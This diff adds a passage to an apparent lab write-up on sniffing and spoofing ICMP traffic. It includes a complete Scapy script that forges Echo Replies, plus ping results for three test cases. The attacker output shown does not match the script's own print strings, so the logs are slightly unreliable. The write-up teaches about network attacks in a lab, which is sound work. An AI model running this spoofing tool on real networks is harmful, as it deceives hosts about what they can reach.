@@ -528,3 +528,165 @@ Reached destination 8.8.8.8 at ttl=1
 ```
 
 Note: In our setup, the script always reaches the destination at TTL=1. This is not typical for real networks, where you would see several hops. The reason is that the script is being run inside a VM, and the network is forwarding packets directly to the destination without showing intermediate routers.
+
+
+###Task 1.4 - Sniffing and Spoofing ICMP Packets
+
+The purpose of this task is to develop a sniff-and-then-spoof attack using Scapy.
+The attacker monitors network traffic and, whenever it detects an ICMP Echo Request, it immediately sends a forged ICMP Echo Reply back to the sender.
+This technique makes the sender believe that the destination host is alive, independently of whether the host actually exists or responds.
+
+
+#### Sniff-and-Spoof Script
+
+The attacker uses the following Python script to monitor ICMP traffic and generate fake replies:
+
+```python
+#!/usr/bin/env python3
+from scapy.all import *
+
+def handle_packet(pkt):
+    if pkt.haslayer(ICMP) and pkt[ICMP].type == 8:  # ICMP Echo Request
+        src_ip = pkt[IP].src
+        dst_ip = pkt[IP].dst
+        icmp_id = pkt[ICMP].id
+        icmp_seq = pkt[ICMP].seq
+        payload = pkt[Raw].load
+
+        print(f"ICMP request intercepted: {src_ip} -> {dst_ip}")
+
+        forged_reply = IP(src=dst_ip, dst=src_ip) / \
+                        ICMP(type=0, id=icmp_id, seq=icmp_seq) / \
+                        payload
+
+        send(forged_reply, verbose=0)
+
+        print(f"Forged reply sent: {dst_ip} -> {src_ip}\n")
+
+def start_sniffing(interface):
+    sniff(
+        iface=interface,
+        filter="icmp and src host 10.9.0.6",
+        prn=handle_packet
+    )
+
+if __name__ == "__main__":
+    start_sniffing("br-3e94266b6f9e")
+```
+
+
+#### Experimental Setup
+
+* The script runs continuously in the **attacker container**
+* **Host B** sends ICMP Echo Requests (`ping`)
+* The attacker attempts to intercept and spoof responses depending on routing behavior
+
+
+#### Case 1 – Ping to a Non-Existing Internet Host (`1.2.3.4`)
+
+#### Attacker Output
+
+```
+Request detected: 10.9.0.6 -> 1.2.3.4
+Spoofed reply sent: 1.2.3.4 -> 10.9.0.6
+```
+
+#### Host B – Ping Result
+
+```bash
+root@hostB:/# ping -c 3 1.2.3.4
+64 bytes from 1.2.3.4: icmp_seq=1 ttl=64 time=24.8 ms
+64 bytes from 1.2.3.4: icmp_seq=2 ttl=64 time=25.6 ms
+64 bytes from 1.2.3.4: icmp_seq=3 ttl=64 time=24.9 ms
+
+--- 1.2.3.4 ping statistics ---
+3 packets transmitted, 3 received, 0% packet loss
+```
+
+#### Routing Information
+
+```bash
+root@hostB:/# ip route get 1.2.3.4
+1.2.3.4 via 10.9.0.1 dev eth0 src 10.9.0.6
+```
+
+#### Analysis
+
+Traffic destined to `1.2.3.4` is forwarded through the attacker (`10.9.0.1`).
+Even though the destination does not exist, ICMP requests still traverse the attacker, enabling it to sniff the packets and generate fake Echo Replies successfully.
+
+
+#### Case 2 – Ping to a Non-Existing LAN Host (`10.9.0.99`)
+
+#### Attacker Output
+
+```
+# No packets captured
+```
+
+#### Host B – Ping Result
+
+```bash
+root@hostB:/# ping -c 3 10.9.0.99
+From 10.9.0.6 icmp_seq=1 Destination Host Unreachable
+From 10.9.0.6 icmp_seq=2 Destination Host Unreachable
+From 10.9.0.6 icmp_seq=3 Destination Host Unreachable
+
+--- 10.9.0.99 ping statistics ---
+3 packets transmitted, 0 received, 100% packet loss
+```
+
+#### Routing Information
+
+```bash
+root@hostB:/# ip route get 10.9.0.99
+10.9.0.99 dev eth0 src 10.9.0.6
+```
+
+#### Analysis
+
+Since `10.9.0.99` belongs to the same subnet, Host B first attempts **ARP resolution**.
+Because no device answers the ARP request, the ICMP packet is never created.
+As a result, the attacker cannot capture or spoof any ICMP traffic in this scenario.
+
+
+#### Case 3 – Ping to an Existing Internet Host (`8.8.8.8`)
+
+#### Attacker Output
+
+```
+Request detected: 10.9.0.6 -> 8.8.8.8
+Spoofed reply sent: 8.8.8.8 -> 10.9.0.6
+```
+
+#### Host B – Ping Result
+
+```bash
+root@hostB:/# ping -c 3 8.8.8.8
+64 bytes from 8.8.8.8: icmp_seq=1 ttl=64 time=23.1 ms
+64 bytes from 8.8.8.8: icmp_seq=1 ttl=61 time=78.9 ms (DUP!)
+64 bytes from 8.8.8.8: icmp_seq=2 ttl=64 time=22.7 ms
+
+--- 8.8.8.8 ping statistics ---
+3 packets transmitted, 3 received, +1 duplicates
+```
+
+#### Routing Information
+
+```bash
+root@hostB:/# ip route get 8.8.8.8
+8.8.8.8 via 10.9.0.1 dev eth0 src 10.9.0.6
+```
+
+#### Analysis
+
+Here, the destination host is real and responds normally.
+However, because the attacker sits on the routing path, it also injects forged ICMP Echo Replies.
+This causes Host B to receive duplicate responses — one legitimate and one spoofed.
+
+
+#### Conclusion
+
+This experiment shows how packet sniffing combined with spoofing can be used to transparently forge network responses.
+
+Overall, the attack highlights how implicit trust in network traffic can be abused when no authentication or integrity mechanisms are in place.
